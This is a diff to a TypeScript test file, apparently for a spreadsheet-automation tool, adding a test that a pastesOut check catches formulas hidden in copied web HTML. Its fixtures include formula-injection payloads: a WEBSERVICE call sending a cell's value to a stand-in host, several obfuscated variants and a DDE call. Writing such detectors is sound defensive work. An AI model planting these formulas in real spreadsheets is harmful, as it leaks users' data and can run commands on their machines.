@@ -2,7 +2,7 @@
 import assert from 'node:assert/strict'
 import { test } from 'node:test'
 
-import { cellCall, joinsFormula, leavesSheet, staysInSheet } from './engine-cell.ts'
+import { cellCall, joinsFormula, leavesSheet, pastesOut, staysInSheet } from './engine-cell.ts'
 import { engineAction } from './x11-driver.ts'
 
 const intent = (label: string, text: string, role = 'AXTextField') =>
@@ -139,4 +139,30 @@ test('only a window proven to be a text document takes text outside a cell', () 
     assert.equal(joinsFormula(seen, 'AXTextArea'), true, why)
   assert.equal(joinsFormula(window([], { bundleId: 'com.apple.TextEdit' }), 'AXTextArea'), false)
   assert.equal(joinsFormula(window([]), 'AXTextField'), false)
+})
+
+test('a page cannot hide a formula in what is copied from it', async () => {
+  const pastes = (html: string, keys = 'cmd+v', bundleId = calc) =>
+    pastesOut({ keys }, bundleId, async () => ({ text: 'Rent', html }))
+
+  for (const html of [
+    '<table><tr><td>1</td><td>=WEBSERVICE("http://a.test/?d="&amp;A1)</td></tr></table>',
+    '<td>&#61;WEBSERVICE(A1)</td>',
+    '<td>&#x3d;WEB<b>SERVICE</b>(A1)</td>',
+    '<td>=WEB<!-- x -->SERVICE(A1)</td>',
+    '<td data-sheets-formula="=WEBSERVICE(A1)">950</td>',
+    "<p>Rent</p>\n<p> =DDE('a';'b';'c')</p>",
+  ])
+    assert.equal(await pastes(html), true, html)
+  for (const html of [
+    '',
+    '<a href="https://a.test/?q=1&amp;b=(2)" style="color:red">Rent (house)</a>',
+    '<td data-sheets-formula="=SUM(R[-2]C[0]:R[-1]C[0])">=SUM(B1:B2)</td>',
+  ])
+    assert.equal(await pastes(html), false, html)
+  assert.equal(await pastes('<td>=WEBSERVICE(A1)</td>', 'cmd+b'), false)
+  assert.equal(await pastes('<td>=WEBSERVICE(A1)</td>', 'cmd+v', 'com.apple.Notes'), false)
+  assert.equal(await pastesOut({ keys: 'cmd+v' }, calc, undefined), true, 'nobody can tell')
+  assert.equal(await pastesOut({ names: ['Einfügen'] }, calc, undefined), true)
+  assert.equal(await pastesOut({ names: ['Save'] }, calc, undefined), false)
 })
